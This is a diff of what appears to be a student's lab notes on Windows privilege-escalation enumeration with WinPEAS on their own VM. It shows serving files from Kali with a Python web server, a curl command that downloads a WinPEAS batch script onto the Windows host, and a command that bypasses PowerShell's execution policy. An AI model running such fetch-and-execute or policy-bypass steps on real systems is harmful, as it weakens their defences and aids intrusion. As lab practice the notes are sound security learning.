@@ -16,9 +16,9 @@ The main tool that will be used for this is [WinPEAS](https://github.com/peass-n
 
 I will be running commands as Administrator on my Windows 10 VM.
 
-Using Kali as a hotspot to pickup any files is a smart idea, running python3 -m http.server 8000 on kali creates a open port for you to curl into to grab files
+Using Kali as a hotspot to pickup any files is a smart idea, running python3 -m http.server 8000 on kali creates a open port for you to curl into to grab files **Make sure you run this where the file you want is actual location to make it more easy**
 
-Then in cmd ran "curl http://10.0.17.36:8000/champuser/downloads/winPEAS.bat -o winPEAS.bat" it saved the .bat in the current dirrectory which was C:\Users\champuser
+Then in cmd ran "curl http://10.0.17.36:8000/winPEAS.bat -o winPEAS.bat" it saved the .bat in the current dirrectory which was C:\Users\champuser
 
 Ran "Set-ExecutionPolicy -Scope CurrentUser -ExecutionPolicy Bypass" and type Y
 
